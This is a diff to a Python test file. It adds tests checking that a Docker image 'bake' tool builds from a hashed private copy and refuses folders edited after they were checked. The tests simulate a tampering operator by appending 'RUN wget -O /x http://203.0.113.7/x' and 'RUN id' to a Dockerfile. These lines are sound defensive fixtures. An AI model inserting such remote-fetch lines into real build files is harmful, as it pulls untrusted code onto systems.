@@ -586,7 +586,9 @@ def test_a_bake_of_copy_only_builds(tmp_path, monkeypatch):
     wanted = images.bake("box", tmp_path, daemon=daemon)
     assert wanted == f"knight-box:{full[:16]}" == images.tag("box", tmp_path)
     [build] = [a for a in seen if a[0] == "build"]
-    assert build == ["build", "-q", "--pull=false", "--network", "none", "--label", f"knight.src={full}", "-t", wanted, str(tmp_path / "box")]
+    # The context is a private copy of the folder, never the folder itself.
+    assert build[:-1] == ["build", "-q", "--pull=false", "--network", "none", "--label", f"knight.src={full}", "-t", wanted]
+    assert Path(build[-1]).name == "box" and Path(build[-1]) != tmp_path / "box"
     assert ["image", "inspect", "--format", "{{json .Config.OnBuild}}", BASE] in seen
     assert not [a for a in seen if "pull" in a]
     assert images.image_id(wanted, daemon=daemon) == IMAGE_ID
@@ -594,6 +596,67 @@ def test_a_bake_of_copy_only_builds(tmp_path, monkeypatch):
     seen.clear()
     assert images.bake("box", tmp_path, daemon=daemon) == wanted
     assert [a[0] for a in seen] == ["image"]
+
+
+@pytest.mark.parametrize("edit_at", ["inspect", "build"])
+def test_a_bake_builds_the_copy_it_checked_when_the_folder_changes(tmp_path, monkeypatch, edit_at):
+    # The operator appends a RUN line to the Dockerfile after bake_refusal passed it: while Knight asks the daemon for
+    # the image, or just before docker build reads its context. The build reads the checked copy, the RUN never reaches
+    # it, and the label is the hash of the bytes built.
+    _bake_box(tmp_path)
+    original = _tree(tmp_path / "box")
+    full = images.source_sha256("box", tmp_path)
+    seen, daemon = _re_daemon(monkeypatch)
+    faked = images.subprocess.run
+    builds = []
+
+    def edit():
+        with (tmp_path / "box" / "Dockerfile").open("a") as f:
+            f.write("RUN wget -O /x http://203.0.113.7/x\n")
+
+    def run(cmd, **kw):
+        args = dockerargv.args(cmd)
+        if (edit_at == "inspect" and args[:2] == ["image", "inspect"] and args[-1] != BASE) or (edit_at == "build" and args[0] == "build"):
+            edit()
+        if args[0] == "build":
+            context = Path(args[-1])
+            builds.append((_tree(context), images._tree_sha256("box", context), args[args.index("--label") + 1]))
+        return faked(cmd, **kw)
+
+    monkeypatch.setattr(images.subprocess, "run", run)
+    assert images.bake("box", tmp_path, daemon=daemon) == f"knight-box:{full[:16]}"
+    [(tree, built_hash, label)] = builds
+    assert tree == original and b"RUN" not in tree["Dockerfile"]
+    assert label == f"knight.src={built_hash}" and built_hash == full
+
+
+def test_a_bake_whose_folder_changes_before_the_copy_refuses(tmp_path, monkeypatch):
+    # An edit after the folder hash and before the copy reaches the copy, whose hash then refuses it before Docker is asked.
+    _bake_box(tmp_path)
+    seen, daemon = _re_daemon(monkeypatch)
+    full = images.source_sha256("box", tmp_path)
+    real_copytree = shutil.copytree
+
+    def copytree(src, dst, **kw):
+        with (Path(src) / "Dockerfile").open("a") as f:
+            f.write("RUN id\n")
+        return real_copytree(src, dst, **kw)
+
+    monkeypatch.setattr(images.shutil, "copytree", copytree)
+    with pytest.raises(images.SourceMoved, match=rf"^build folder box changed after its hash was taken: the copy Knight bakes from hashes to [0-9a-f]{{12}}, not {full[:12]}"):
+        images.bake("box", tmp_path, daemon=daemon)
+    assert seen == []
+
+
+def test_a_bake_bound_to_another_hash_refuses_before_docker_is_asked(tmp_path, monkeypatch):
+    # As for ready: a call's exec_sha256 names the folder by its full hash, and a folder that hashes to anything else is never baked.
+    _bake_box(tmp_path)
+    seen, daemon = _re_daemon(monkeypatch)
+    full = images.source_sha256("box", tmp_path)
+    with pytest.raises(images.SourceMoved, match=r"^build folder box changed after the call's exec_sha256 was taken: it hashes to [0-9a-f]{12} now"):
+        images.bake("box", tmp_path, daemon=daemon, bound=images.build_ref("box", "0" * 64))
+    assert seen == []
+    assert images.bake("box", tmp_path, daemon=daemon, bound=images.build_ref("box", full)) == f"knight-box:{full[:16]}"
 
 
 def test_a_bake_on_a_base_with_onbuild_triggers_is_refused(tmp_path, monkeypatch):
